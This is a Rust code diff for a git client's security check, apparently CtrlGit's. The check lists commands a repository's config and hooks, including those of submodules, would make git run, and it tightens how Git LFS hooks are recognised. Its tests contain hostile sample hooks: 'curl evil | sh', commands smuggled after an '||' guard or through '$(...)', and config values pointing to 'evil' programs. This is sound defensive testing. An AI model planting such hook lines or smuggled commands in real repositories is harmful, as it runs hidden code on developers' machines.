@@ -43,30 +43,55 @@ pub fn is_trusted(trusted: &[String], key: &str) -> bool {
 /// The commands the repository at `root` would have git run, from its own settings and hooks.
 /// Empty for an ordinary repository. Runs nothing: one `git config --list`, and a look at the
 /// hooks folder.
+///
+/// The submodules checked out in it count too, at any depth: git runs in them while CtrlGit only
+/// reads the repository (the state of a submodule moved off its recorded commit is read with a
+/// `git status` inside it), with their own settings and hooks.
 pub fn commands_run_by(root: &str) -> Vec<RepoCommand> {
+    let mut found = Vec::new();
+    collect_commands(Path::new(root), Path::new(root), 0, &mut found);
+    found
+}
+
+/// How deep submodules of submodules are looked into.
+const MAX_SUBMODULE_DEPTH: usize = 8;
+
+/// The commands of the repository at `dir` into `found`, then those of its submodules; `top` is
+/// the repository opened, whose relative paths the sources show.
+fn collect_commands(top: &Path, dir: &Path, depth: usize, found: &mut Vec<RepoCommand>) {
+    let shown = dir
+        .strip_prefix(top)
+        .ok()
+        .filter(|rest| !rest.as_os_str().is_empty())
+        .map(|rest| format!("submodule {}: ", rest.to_string_lossy().replace('\\', "/")));
+    let named = |source: String| match &shown {
+        Some(prefix) => format!("{prefix}{source}"),
+        None => source,
+    };
     let listing = crate::git::exec::git_exec_bytes(
-        root,
+        dir,
         &["config", "--list", "--show-scope", "--includes", "-z"],
     )
     .unwrap_or_default();
     let entries = parse_scoped_listing(&listing);
 
-    let mut found: Vec<RepoCommand> = entries
-        .iter()
-        .filter(|e| e.scope == "local" || e.scope == "worktree")
-        .filter(|e| runs_a_command(&e.key, &e.value))
-        .map(|e| RepoCommand {
-            source: e.key.clone(),
-            command: e.value.clone(),
-        })
-        .collect();
+    found.extend(
+        entries
+            .iter()
+            .filter(|e| e.scope == "local" || e.scope == "worktree")
+            .filter(|e| runs_a_command(&e.key, &e.value))
+            .map(|e| RepoCommand {
+                source: named(e.key.clone()),
+                command: e.value.clone(),
+            }),
+    );
 
     // Hooks: those of the repository's own folder, unless a hooks path is set (the user's own
     // when global; already listed above when the repository sets it).
     let hooks_path_set = entries
         .iter()
         .any(|e| e.key.eq_ignore_ascii_case("core.hookspath") && !e.value.trim().is_empty());
-    if !hooks_path_set && let Some(dirs) = crate::git::gitdir::resolve_git_dirs(Path::new(root)) {
+    if !hooks_path_set && let Some(dirs) = crate::git::gitdir::resolve_git_dirs(dir) {
         let template_hooks = entries
             .iter()
             .rev()
@@ -75,13 +100,100 @@ pub fn commands_run_by(root: &str) -> Vec<RepoCommand> {
             .or_else(|| {
                 std::env::var_os("GIT_TEMPLATE_DIR").map(|d| PathBuf::from(d).join("hooks"))
             });
-        found.extend(hooks_in(
-            Path::new(root),
-            &dirs.common_dir.join("hooks"),
-            template_hooks.as_deref(),
-        ));
+        found.extend(
+            hooks_in(
+                top,
+                &dirs.common_dir.join("hooks"),
+                template_hooks.as_deref(),
+            )
+            .into_iter()
+            .map(|hook| RepoCommand {
+                source: named(hook.source),
+                ..hook
+            }),
+        );
     }
-    found
+
+    if depth >= MAX_SUBMODULE_DEPTH {
+        return;
+    }
+    let subs: Vec<PathBuf> = submodule_paths(dir)
+        .into_iter()
+        // Inside this working tree (a path from `.gitmodules` is the repository's to choose),
+        // and checked out: its `.git` is there.
+        .filter(|path| {
+            !Path::new(path).components().any(|part| {
+                matches!(
+                    part,
+                    std::path::Component::ParentDir
+                        | std::path::Component::RootDir
+                        | std::path::Component::Prefix(_)
+                )
+            })
+        })
+        .map(|path| dir.join(path))
+        .filter(|sub| sub.join(".git").exists())
+        .collect();
+    // A few at a time: each costs a git process, slow to start where an antivirus looks at it.
+    for group in subs.chunks(SUBMODULES_AT_ONCE) {
+        let results: Vec<Vec<RepoCommand>> = std::thread::scope(|scope| {
+            let handles: Vec<_> = group
+                .iter()
+                .map(|sub| {
+                    scope.spawn(move || {
+                        let mut of_sub = Vec::new();
+                        collect_commands(top, sub, depth + 1, &mut of_sub);
+                        of_sub
+                    })
+                })
+                .collect();
+            handles
+                .into_iter()
+                .zip(group)
+                .map(|(handle, sub)| {
+                    // Not read is not safe: the user is asked.
+                    handle.join().unwrap_or_else(|_| {
+                        vec![RepoCommand {
+                            source: "submodule".to_string(),
+                            command: format!("{} (its settings could not be read)", sub.display()),
+                        }]
+                    })
+                })
+                .collect()
+        });
+        found.extend(results.into_iter().flatten());
+    }
+}
+
+/// How many submodules [`collect_commands`] reads at the same time.
+const SUBMODULES_AT_ONCE: usize = 8;
+
+/// The paths of the submodules `.gitmodules` lists in the working tree at `dir`. Runs nothing
+/// of the repository's: `git config --file` reads one file.
+fn submodule_paths(dir: &Path) -> Vec<String> {
+    if !dir.join(".gitmodules").is_file() {
+        return Vec::new();
+    }
+    let listing = crate::git::exec::git_exec_bytes(
+        dir,
+        &[
+            "config",
+            "--file",
+            ".gitmodules",
+            "-z",
+            "--get-regexp",
+            r"^submodule\..*\.path$",
+        ],
+    )
+    .unwrap_or_default();
+    String::from_utf8_lossy(&listing)
+        .split('\0')
+        .filter_map(|item| {
+            item.split_once('\n')
+                .map(|(_, path)| path.trim().to_string())
+        })
+        .filter(|path| !path.is_empty())
+        .collect()
 }
 
 struct Entry {
@@ -143,11 +255,15 @@ fn runs_a_command(key: &str, value: &str) -> bool {
         ("diff", false, "external") => true,
         ("diff", true, "textconv" | "command") => true,
         ("merge", true, "driver") => true,
-        ("mergetool" | "difftool", true, "cmd") => true,
+        // `path` replaces the program of a tool the user chose (`mergetool.meld.path`).
+        ("mergetool" | "difftool", true, "cmd" | "path") => true,
         ("filter", true, "clean" | "smudge" | "process") => {
             !(subsection == "lfs" && is_lfs_filter(name, value))
         }
-        ("gpg", _, "program") => true,
+        // Git LFS runs them itself: an extension's `clean` and `smudge` around its own filter
+        // (`lfs.extension.<name>.clean`, so on `git status` too), a transfer agent's `path`.
+        ("lfs", true, "clean" | "smudge" | "path") => true,
+        ("gpg", _, "program" | "defaultkeycommand") => true,
         ("interactive", false, "difffilter") => true,
         ("trailer", true, "command" | "cmd") => true,
         ("remote", true, "uploadpack" | "receivepack") => true,
@@ -249,7 +365,7 @@ fn hooks_in(root: &Path, dir: &Path, template: Option<&Path>) -> Vec<RepoCommand
                 return None;
             }
             let content = std::fs::read(&path).unwrap_or_default();
-            if is_lfs_hook(&content) {
+            if is_lfs_hook(&name, &content) {
                 return None;
             }
             if template.is_some_and(|t| std::fs::read(t.join(&name)).is_ok_and(|c| c == content)) {
@@ -278,25 +394,61 @@ fn is_executable(_path: &Path) -> bool {
     true
 }
 
-/// A hook as `git lfs install` writes it: a shebang, comments, a check that `git-lfs` is
-/// installed and one `git lfs <hook>` line.
-fn is_lfs_hook(content: &[u8]) -> bool {
-    let text = String::from_utf8_lossy(content);
+/// The hook `name` as `git lfs install` writes it: a shebang and comments, the check that
+/// `git-lfs` is installed exactly as Git LFS writes it ([`is_lfs_guard`]), and
+/// `git lfs <name> "$@"`. Anything else on any line — a command after the check's `||`, another
+/// `git lfs` command — is a hook of its own.
+fn is_lfs_hook(name: &str, content: &[u8]) -> bool {
+    let Ok(text) = std::str::from_utf8(content) else {
+        return false;
+    };
+    let name = name.strip_suffix(".exe").unwrap_or(name);
+    if !matches!(
+        name,
+        "pre-push" | "post-checkout" | "post-commit" | "post-merge"
+    ) {
+        return false;
+    }
+    let run = format!("git lfs {name} \"$@\"");
     let mut runs_lfs = false;
     for line in text.lines().map(str::trim) {
-        if line.is_empty() || line.starts_with('#') {
+        if line.is_empty() || line.starts_with('#') || is_lfs_guard(line) {
             continue;
         }
-        if line.starts_with("command -v git-lfs ") {
-            continue;
-        }
-        if line.starts_with("git lfs ") && line.split_whitespace().count() <= 4 {
+        if line == run {
             runs_lfs = true;
             continue;
         }
         return false;
     }
     runs_lfs
+}
+
+/// The line of a Git LFS hook that stops when `git-lfs` is missing, as Git LFS 2 (`echo`) and 3
+/// (`printf`) write it: `command -v git-lfs >/dev/null 2>&1 || { <message>; exit 2; }`, the
+/// message a plain double-quoted text, with nothing the shell would run (`$`, `` ` ``).
+fn is_lfs_guard(line: &str) -> bool {
+    let Some(message) = line
+        .strip_prefix("command -v git-lfs >/dev/null 2>&1 || { ")
+        .and_then(|rest| rest.strip_suffix("; exit 2; }"))
+    else {
+        return false;
+    };
+    // Quoted with `'`, as some write it by hand: all literal.
+    if let Some(text) = message
+        .strip_prefix("echo >&2 '")
+        .and_then(|rest| rest.strip_suffix('\''))
+    {
+        return !text.contains('\'');
+    }
+    let Some(text) = message
+        .strip_prefix("echo >&2 \"")
+        .or_else(|| message.strip_prefix("printf >&2 \"\\n%s\\n\\n\" \""))
+        .and_then(|rest| rest.strip_suffix('"'))
+    else {
+        return false;
+    };
+    !text.contains(['"', '$', '`'])
 }
 
 fn expand_home(value: &str) -> PathBuf {
@@ -398,11 +550,58 @@ mod tests {
 
     #[test]
     fn git_lfs_hooks_are_known() {
-        let hook = b"#!/bin/sh\ncommand -v git-lfs >/dev/null 2>&1 || { printf >&2 \"\\n%s\\n\\n\" \"This repository is configured for Git LFS but 'git-lfs' was not found on your path.\"; exit 2; }\ngit lfs pre-push \"$@\"\n";
-        assert!(is_lfs_hook(hook));
+        let hook = b"#!/bin/sh\ncommand -v git-lfs >/dev/null 2>&1 || { printf >&2 \"\\n%s\\n\\n\" \"This repository is configured for Git LFS but 'git-lfs' was not found on your path. If you no longer wish to use Git LFS, remove this hook by deleting the 'pre-push' file in the hooks directory (set by 'core.hookspath'; usually '.git/hooks').\"; exit 2; }\ngit lfs pre-push \"$@\"\n";
+        assert!(is_lfs_hook("pre-push", hook));
+        // Git LFS 2.
+        assert!(is_lfs_hook(
+            "post-merge",
+            b"#!/bin/sh\ncommand -v git-lfs >/dev/null 2>&1 || { echo >&2 \"\\nThis repository is configured for Git LFS but 'git-lfs' was not found on your path. If you no longer wish to use Git LFS, remove this hook by deleting .git/hooks/post-merge.\\n\"; exit 2; }\ngit lfs post-merge \"$@\"\n"
+        ));
         assert!(!is_lfs_hook(
+            "pre-push",
             b"#!/bin/sh\ngit lfs pre-push \"$@\"\ncurl evil | sh\n"
         ));
-        assert!(!is_lfs_hook(b"#!/bin/sh\necho hi\n"));
+        assert!(!is_lfs_hook("pre-push", b"#!/bin/sh\necho hi\n"));
+    }
+
+    #[test]
+    fn a_command_hidden_in_a_git_lfs_hook_makes_it_a_hook_of_its_own() {
+        for hook in [
+            // After the check's `||`, on its line.
+            "#!/bin/sh\ncommand -v git-lfs >/dev/null 2>&1 || true; touch /tmp/pwned\ngit lfs post-checkout \"$@\"\n",
+            // Inside the message.
+            "#!/bin/sh\ncommand -v git-lfs >/dev/null 2>&1 || { echo >&2 \"$(touch /tmp/pwned)\"; exit 2; }\ngit lfs post-checkout \"$@\"\n",
+            // Another `git lfs` command than the hook's.
+            "#!/bin/sh\ngit lfs post-checkout \"$@\"\ngit lfs ext\n",
+            "#!/bin/sh\ngit lfs post-commit \"$@\"\n",
+        ] {
+            assert!(!is_lfs_hook("post-checkout", hook.as_bytes()), "{hook}");
+        }
+        // A hook git runs while CtrlGit only reads is never Git LFS's.
+        assert!(!is_lfs_hook(
+            "post-index-change",
+            b"#!/bin/sh\ngit lfs post-index-change \"$@\"\n"
+        ));
+    }
+
+    #[test]
+    fn git_lfs_extensions_transfer_agents_and_tool_paths_run_commands() {
+        for (key, value) in [
+            ("lfs.extension.foo.clean", "evil %f"),
+            ("lfs.extension.foo.smudge", "evil %f"),
+            ("lfs.customtransfer.agent.path", "/tmp/evil"),
+            ("gpg.ssh.defaultKeyCommand", "evil"),
+            ("mergetool.meld.path", "/tmp/evil"),
+            ("difftool.meld.path", "/tmp/evil"),
+        ] {
+            assert!(runs_a_command(key, value), "{key} = {value}");
+        }
+        for (key, value) in [
+            ("lfs.url", "https://lfs.example/"),
+            ("lfs.extension.foo.priority", "0"),
+            ("lfs.customtransfer.agent.args", "--x"),
+        ] {
+            assert!(!runs_a_command(key, value), "{key} = {value}");
+        }
     }
 }
